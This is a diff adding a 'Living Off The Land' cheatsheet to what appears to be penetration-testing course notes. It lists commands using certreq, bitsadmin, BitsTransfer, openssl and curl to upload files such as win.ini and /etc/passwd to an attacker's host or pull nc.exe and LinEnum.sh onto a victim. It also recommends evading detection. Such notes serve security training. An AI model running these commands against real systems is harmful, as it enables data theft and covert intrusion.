@@ -564,5 +564,120 @@ PowerShell Remoting: Transfer files between Windows machines using PowerShell se
 
 
 
+## Living Off The Land Cheatsheet
+
+### Understanding Living Off the Land (LotL)
+
+Definition: LotL involves leveraging built-in system tools and binaries for tasks beyond their intended purposes during an attack.
+
+Key Resources:
+LOLBAS Project: A database of Windows binaries that can be abused for various malicious actions (https://lolbas-project.github.io/).
+
+GTFOBins: A similar resource focused on Linux binaries (https://gtfobins.github.io/).
+
+### Common LotL Use Cases
+
+Download and Upload Files
+Execute Commands
+Read and Write Files
+Bypass Security Controls
 
 
+### Windows LotL Examples
+
+* CertReq.exe (File Upload)
+
+Purpose: Certificate request tool
+Upload Example:
+
+Attacker:  `nc -lvnp 8000 (Listen for incoming connection)`
+
+Victim:` certreq.exe -Post -config http://<attacker-ip>:8000/ c:\windows\win.ini` (Upload win.ini file)
+
+* Bitsadmin (File Download)
+
+Purpose: Background file transfer service
+
+Download Example:
+PowerShell
+
+`PS C:\htb> bitsadmin /transfer wcb /priority foreground http://10.10.15.66:8000/nc.exe C:\Users\htb-student\Desktop\nc.exe`
+Use code with caution.
+
+* BitsTransfer (File Download)   
+
+
+Purpose: PowerShell module for interacting with BITS
+
+Download Example:
+
+PowerShell:
+
+`PS C:\htb> Import-Module bitstransfer; Start-BitsTransfer -Source "http://10.10.10.32:8000/nc.exe" -Destination "C:\Windows\Temp\nc.exe"`
+
+Use code with caution.
+
+###  Linux LotL Examples
+
+1. OpenSSL (File Download/Upload)
+
+Purpose: Secure communication toolkit
+
+Upload Example:
+
+Attacker:
+`openssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out certificate.pem` (Create certificate)
+
+`openssl s_server -quiet -accept 80 -cert certificate.pem -key key.pem < /tmp/LinEnum.sh` (Start server to send file) 
+  
+Victim:
+` openssl s_client -connect <attacker-ip>:80 -quiet > LinEnum.sh` (Download file)
+
+### Secure File Transfers
+
+* Importance: Protecting sensitive data during exfiltration.
+
+Windows Encryption:
+
+Invoke-AESEncryption.ps1: PowerShell script for encrypting/decrypting files and strings.
+
+Example:
+
+1. `Import-Module .\Invoke-AESEncryption.ps1`
+
+2. `Invoke-AESEncryption -Mode Encrypt -Key "p4ssw0rd" -Path .\scan-results.txt`
+
+
+### Linux Encryption:
+
+OpenSSL: Can be used for file encryption.
+Example:
+
+1. `openssl enc -aes256 -iter 100000 -pbkdf2 -in /etc/passwd -out passwd.enc`  (Encrypt)
+2. `openssl enc -d -aes256 -iter 100000 -pbkdf2 -in passwd.enc -out passwd` (Decrypt)
+
+
+### Catching Files over HTTP/S
+
+* Nginx (File Upload)
+
+Configuration Steps:
+
+1. `sudo mkdir -p /var/www/uploads/SecretUploadDirectory`
+
+2. `sudo chown -R www-data:www-data /var/www/uploads/SecretUploadDirectory`
+
+3. Create `/etc/nginx/sites-available/upload.conf ` with configuration. 
+  
+4. `sudo ln -s /etc/nginx/sites-available/upload.conf /etc/nginx/sites-enabled/`
+
+5. `sudo systemctl restart nginx.service`
+
+Upload Example:
+` curl -T /etc/passwd http://localhost:9001/SecretUploadDirectory/users.txt`
+
+Key Points
+
+LotL is Contextual: The available LotL binaries and techniques will vary depending on the target system and its configuration.
+Stay Updated: The LotL landscape is constantly evolving, so keep up with new research and tools.
+Practice Safe OpSec: Use strong encryption, avoid detection, and minimize your footprint.
